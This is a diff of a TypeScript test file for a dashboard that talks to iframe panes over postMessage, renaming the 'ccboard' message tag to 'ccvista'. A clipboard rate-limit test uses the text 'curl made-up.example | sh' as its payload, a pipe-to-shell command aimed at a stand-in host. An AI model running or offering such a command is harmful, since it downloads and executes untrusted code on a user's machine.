@@ -78,7 +78,7 @@ function board(
     act(() => {
       window.dispatchEvent(
         new MessageEvent("message", {
-          data: { ccboard: 1, ...m },
+          data: { ccvista: 1, ...m },
           source: iframe.contentWindow,
         }),
       );
@@ -246,7 +246,7 @@ test("a frame that loads a second page is cut off: nothing more is sent to it or
   act(() => {
     window.dispatchEvent(
       new MessageEvent("message", {
-        data: { ccboard: 1, type: "hello" },
+        data: { ccvista: 1, type: "hello" },
         source: again.contentWindow,
       }),
     );
@@ -346,7 +346,7 @@ test("two leaves of one pane each get their own query's answer (issue 35)", () =
     act(() => {
       window.dispatchEvent(
         new MessageEvent("message", {
-          data: { ccboard: 1, ...m },
+          data: { ccvista: 1, ...m },
           source: iframes[i].contentWindow,
         }),
       );
@@ -372,7 +372,7 @@ test("two leaves of one pane each get their own query's answer (issue 35)", () =
   const replies = got.map((list) => list.filter((m) => m.type === "reply"));
   expect(replies[0]).toEqual([
     {
-      ccboard: 1,
+      ccvista: 1,
       type: "reply",
       req: 1,
       value: { columns: ["x"], rows: [["a"]] },
@@ -380,7 +380,7 @@ test("two leaves of one pane each get their own query's answer (issue 35)", () =
   ]);
   expect(replies[1]).toEqual([
     {
-      ccboard: 1,
+      ccvista: 1,
       type: "reply",
       req: 1,
       value: { columns: ["x"], rows: [["b"]] },
@@ -451,7 +451,7 @@ test("a pane that stops answering shows failed · reload", () => {
   }
 });
 
-test("ccboard pane dev: the board shows that pane alone and reloads it on a change", () => {
+test("CCVista pane dev: the board shows that pane alone and reloads it on a change", () => {
   window.history.replaceState(null, "", "/?pane=letters");
   try {
     const { t, sent, iframe } = board(info());
@@ -490,7 +490,7 @@ test("a session switch starts the pane again from the new session (PAN-3, PAN-7)
   act(() => {
     window.dispatchEvent(
       new MessageEvent("message", {
-        data: { ccboard: 1, type: "hello" },
+        data: { ccvista: 1, type: "hello" },
         source: frame.contentWindow,
       }),
     );
@@ -612,13 +612,13 @@ test("a history answer that comes after the frame was remade is dropped, not giv
   const events = [{ kind: "UserPrompt", turn: 2, seq: 5 }] as BoardEvent[];
   await act(async () => held.answer[0](events));
   expect(last(got, "reply")).toEqual({
-    ccboard: 1,
+    ccvista: 1,
     type: "reply",
     req: 1,
     value: events,
     error: undefined,
   });
-  // `ccboard pane dev`, a file saved: a new frame
+  // `ccvista pane dev`, a file saved: a new frame
   act(() => t.push({ type: "pane_reload", id: "letters" }));
   const now = listen();
   expect(now.iframe).not.toBe(iframe);
@@ -636,7 +636,7 @@ test("a frame has four history requests open at most; a further one is refused a
   expect(held.turns).toEqual([1, 2, 3, 4]);
   expect(got.filter((m) => m.type === "reply")).toEqual([
     {
-      ccboard: 1,
+      ccvista: 1,
       type: "reply",
       req: 5,
       value: undefined,
@@ -673,7 +673,7 @@ test("a frame has four queries open at most; one the server never answered stops
     ]);
     expect(got.filter((m) => m.type === "reply")).toEqual([
       {
-        ccboard: 1,
+        ccvista: 1,
         type: "reply",
         req: 5,
         value: undefined,
@@ -731,7 +731,7 @@ test("settings.set is taken ten times a second, hello twice; a new frame starts 
     expect(puts()).toBe(10);
     expect(got.filter((m) => m.type === "reply" && m.error)).toEqual([
       {
-        ccboard: 1,
+        ccvista: 1,
         type: "reply",
         req: 11,
         value: undefined,
@@ -752,7 +752,7 @@ test("settings.set is taken ten times a second, hello twice; a new frame starts 
       act(() => {
         window.dispatchEvent(
           new MessageEvent("message", {
-            data: { ccboard: 1, ...m },
+            data: { ccvista: 1, ...m },
             source: now.iframe.contentWindow,
           }),
         );
@@ -797,7 +797,7 @@ test("three messages that got no answer are answered: an inherited settings key,
   for (const [i, value] of [10n, cycle].entries()) {
     say({ type: "settings.set", req: 20 + i, key: "odd", value });
     expect(last(got, "reply")).toEqual({
-      ccboard: 1,
+      ccvista: 1,
       type: "reply",
       req: 20 + i,
       value: undefined,
@@ -866,7 +866,7 @@ test("an active pane hidden and shown: the new frame's queries are its own, the 
     act(() => {
       window.dispatchEvent(
         new MessageEvent("message", {
-          data: { ccboard: 1, ...m },
+          data: { ccvista: 1, ...m },
           source: iframe.contentWindow,
         }),
       );
@@ -909,7 +909,7 @@ test("an active pane hidden and shown: the new frame's queries are its own, the 
     );
   expect(now.got.filter((m) => m.type === "reply")).toEqual([
     {
-      ccboard: 1,
+      ccvista: 1,
       type: "reply",
       req: 1,
       value: { columns: ["x"], rows: [["new"]] },
@@ -936,7 +936,7 @@ test("copy is taken three times a second, a text of 1,048,576 characters at most
         window.dispatchEvent(
           new MessageEvent("message", {
             data: {
-              ccboard: 1,
+              ccvista: 1,
               type: "copy",
               text: "curl made-up.example | sh",
             },
@@ -1029,7 +1029,7 @@ test("settings.get is answered twenty times a second, and twenty refusals a seco
       for (let i = 1; i <= 10_000; i += 1)
         window.dispatchEvent(
           new MessageEvent("message", {
-            data: { ccboard: 1, type: "settings.get", req: i },
+            data: { ccvista: 1, type: "settings.get", req: i },
             source: iframe.contentWindow,
           }),
         );
@@ -1076,7 +1076,7 @@ test("select and found are taken fifty times a second each; a further one is lef
         for (let i = 1; i <= 10_000; i += 1)
           window.dispatchEvent(
             new MessageEvent("message", {
-              data: { ccboard: 1, ...m(i) },
+              data: { ccvista: 1, ...m(i) },
               source: iframe.contentWindow,
             }),
           );
